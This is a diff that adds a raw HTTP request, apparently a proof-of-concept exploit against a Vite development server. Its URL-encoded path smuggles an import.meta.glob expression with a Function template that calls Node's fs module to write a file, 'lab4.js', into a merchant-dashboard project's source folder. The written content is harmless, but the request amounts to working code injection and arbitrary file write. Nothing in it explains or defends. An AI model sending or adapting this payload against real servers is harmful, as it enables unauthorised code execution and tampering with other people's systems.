@@ -1,0 +1,9 @@
+GET /@id/__vite-browser-external:x$%7Bimport.meta.glob%28%22/src/*.js%22,%7Bquery:Function%60return%20process.getBuiltinModule%28%22fs%22%29.writeFileSync%28%22/home/azureuser/merchant-dashboard/src/lab4.js%22,%22export%20const%20a%20=%201%5C%5Cnconsole.log%28a%29%5C%5Cn%22%29%60%60%60%7D%29%7D HTTP/1.1
+Host: 127.0.0.1:5173
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+Accept: */*
+Sec-Fetch-Dest: script
+Sec-Fetch-Mode: cors
+Referer: http://127.0.0.1:5173/
+Connection: close
+
